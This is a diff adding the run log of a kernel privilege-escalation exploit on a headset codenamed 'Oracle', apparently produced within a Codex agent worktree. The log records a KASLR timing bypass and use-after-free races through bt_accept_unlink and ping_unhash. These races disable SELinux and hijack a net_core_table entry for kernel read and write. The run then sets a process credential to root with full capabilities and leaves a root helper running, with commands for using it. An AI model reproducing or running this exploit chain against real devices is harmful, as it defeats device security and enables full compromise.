@@ -1,0 +1,67 @@
+### start 2026-12-19T03:51:39 serial=2G0YC1ZF8T0B2C mode=xhit opts='attempts=3000 any=2'
+### program C:/Users/walke/Documents/Codex/worktrees/aftervibe-main/work/aftershock_v1.1.2_oracle_recovery/extracted/MikeyboxMod/aftershock/zml_udpx md5 b9deb91f4df7af2cfb894e27c691f55f
+### push
+C:/Users/walke/Documents/Codex/worktrees/aftervibe-main/work/aftershock_v1.1.2_oracle_recovery/extracted/MikeyboxMod/aftershock/zml_udpx: 1 file pushed, 0 skipped. 137.3 MB/s (9069232 bytes in 0.063s)
+push rc=0
+C:/Users/walke/Documents/Codex/worktrees/aftervibe-main/work/aftershock_v1.1.2_oracle_recovery/extracted/MikeyboxMod/aftershock/device\zml_root.sh: 1 file pushed, 0 skipped. 3.1 MB/s (937 bytes in 0.000s)
+push rc=0
+b9deb91f4df7af2cfb894e27c691f55f  /data/local/tmp/zml_udpx
+4753a71c70de77a21041da504a81c83b  /data/local/tmp/zml_root
+### before
+boot=f5b17103-3893-4c82-b94d-f5a2aabcaf10 enforce=Enforcing su= panic=cat: /proc/sys/kernel/panic: Permission denied
+### run as the shell user, bounded to 180 s
+blocks 65536, under 120 ticks on average 18
+  fast blocks, index:average ticks: 12694:63 12695:59 12696:59 12697:62 12698:62 12699:61 12700:64 12701:57 12702:54 12703:58 12704:61 12706:49 12707:52 12708:56 12709:42 12710:47 12711:60 12714:53
+  the lowest index of all: start 0xffffffd008000000, stride 0x200000
+  candidate 12694 at 0xffffffd63ac00000 (17 of 20 blocks above are fast): this block 73 on average; the block below 496 on average, lowest 445 (6.14 times): the lower edge of the image
+lowest block of the image, its lower edge measured again: 0xffffffd63ac00000
+this headset is Oracle (serial 2G0YC1ZF8T0B2C): xhit runs here only with any=2.
+run: the use-after-free is attempted. This is for a headset that may crash.
+allowed cpus: 4  (1)
+one iteration of the fine delay: 0.42 ns; _text 0xffffffd63ac00000
+the SELinux switch reads 1 (enforcing)
+job 0 (the SELinux word lowered by one through bt_accept_unlink): up to 3000 attempts
+  batch 1: 256 pages made in 30.0 ms, 6448 sockets closed in 67.8 ms, 208 kept
+job 0 (the SELinux word lowered by one through bt_accept_unlink): the effect is there after 22 attempts (21 run together)
+job 0 (the SELinux word lowered by one through bt_accept_unlink) over: 22 attempts, 21 run together, 22 sockets used, 0.1 s
+  when the packet was through after the go, in us: under 200: 1, 200 to 400: 0, 400 to 600: 18, 600 to 800: 1, 800 to 1000: 1, 1000 to 1500: 0, 1500 and more: 0; negative: 0
+  the close of the victim, in us: under 50: 21, 50 to 100: 0, 100 to 200: 0, 200 to 500: 0, 500 to 1000: 0, 1000 and more: 0; the slowest 18; 0 attempt(s) without an allocation because the close ended late
+job 1 (entry 24 of net_core_table opened through ping_unhash): up to 3000 attempts
+job 1 (entry 24 of net_core_table opened through ping_unhash): the effect is there after 17 attempts (17 run together)
+job 1 (entry 24 of net_core_table opened through ping_unhash) over: 17 attempts, 17 run together, 17 sockets used, 0.0 s
+  when the packet was through after the go, in us: under 200: 0, 200 to 400: 0, 400 to 600: 17, 600 to 800: 0, 800 to 1000: 0, 1000 to 1500: 0, 1500 and more: 0; negative: 0
+  the close of the victim, in us: under 50: 17, 50 to 100: 0, 100 to 200: 0, 200 to 500: 0, 500 to 1000: 0, 1000 and more: 0; the slowest 34; 0 attempt(s) without an allocation because the close ended late
+job 2 (entry 24 of net_core_table pointed at the table through ping_unhash): up to 3000 attempts
+job 2 (entry 24 of net_core_table pointed at the table through ping_unhash): the effect is there after 57 attempts (57 run together)
+job 2 (entry 24 of net_core_table pointed at the table through ping_unhash) over: 57 attempts, 57 run together, 57 sockets used, 0.0 s
+  when the packet was through after the go, in us: under 200: 0, 200 to 400: 0, 400 to 600: 56, 600 to 800: 1, 800 to 1000: 0, 1000 to 1500: 0, 1500 and more: 0; negative: 0
+  the close of the victim, in us: under 50: 57, 50 to 100: 0, 100 to 200: 0, 200 to 500: 0, 500 to 1000: 0, 1000 and more: 0; the slowest 32; 0 attempt(s) without an allocation because the close ended late
+the kernel writes are done: 96 sockets used. Now the ordinary reads and writes.
+after: the data pointer of entry 0 (wmem_max) is as the image again
+after: init_task read through the table: pid 0, real_cred 0xffffffd63d3d9d28, cred 0xffffffd63d3d9d28, name swapper/0
+after: the credential of the child (pid 9861) at 0xffffff87a27c4240: use count 2, uid 2000, gid 2000, euid 2000, egid 2000, fsuid 2000, fsgid 2000; capabilities permitted 0000000000000000, effective 0000000000000000
+after: the credential of the child is uid 0 with every capability; it is released
+after: the helper answers: uid=0(root) gid=0(root) groups=0(root) context=u:r:shell:s0
+done. /data/local/tmp/zml_root runs as root. Use it: echo id > /data/local/tmp/zml_cmd; sleep 1; cat /data/local/tmp/zml_done
+it ends at the next reboot, or earlier: kill "$(cat /data/local/tmp/zml_root.pid)"
+xrestore: the table is as the image: the window is closed
+the kernel table is as it was: the window is closed
+setxattr calls: 0 accepted (not expected), 95 refused with EOPNOTSUPP, 0 with EACCES or EPERM, 0 other; 112 sockets left open of 208 kept
+rc=0
+### after
+boot=f5b17103-3893-4c82-b94d-f5a2aabcaf10 enforce=Permissive panic=-1 core_pattern=core
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid),3012(readtracefs) context=u:r:shell:s0
+-rw-rw-rw-   1 root  root        60 2026-12-19 03:51 zml_done
+drwxrwxrwx   2 shell shell     4096 2026-12-16 20:53 zml_finish
+-rw-rw-rw-   1 root  root       598 2026-12-16 20:53 zml_finish_stage1.result
+-rw-rw-rw-   1 root  root       685 2026-12-16 20:54 zml_finish_stage2.result
+-rw-r--r--   1 root  root        18 2026-12-17 18:18 zml_ripc_1816_trace_state.instances.before
+-rw-r--r--   1 root  root         0 2026-12-17 18:18 zml_ripc_1816_trace_state.uprobes.before
+-rw-r--r--   1 root  root        18 2026-12-17 20:25 zml_ripc_2025_state_path.instances.before
+-rw-r--r--   1 root  root         0 2026-12-17 20:25 zml_ripc_2025_state_path.uprobes.before
+-rwxr-xr-x   1 shell shell      937 2026-12-18 08:28 zml_root
+-rw-rw-rw-   1 root  root      3924 2026-12-19 03:51 zml_root.log
+-rw-rw-rw-   1 root  root         5 2026-12-19 03:51 zml_root.pid
+-rwxr-xr-x   1 shell shell  9069232 2026-12-18 08:28 zml_udpx
+### new kernel log lines
+### end 2026-12-19T03:51:44
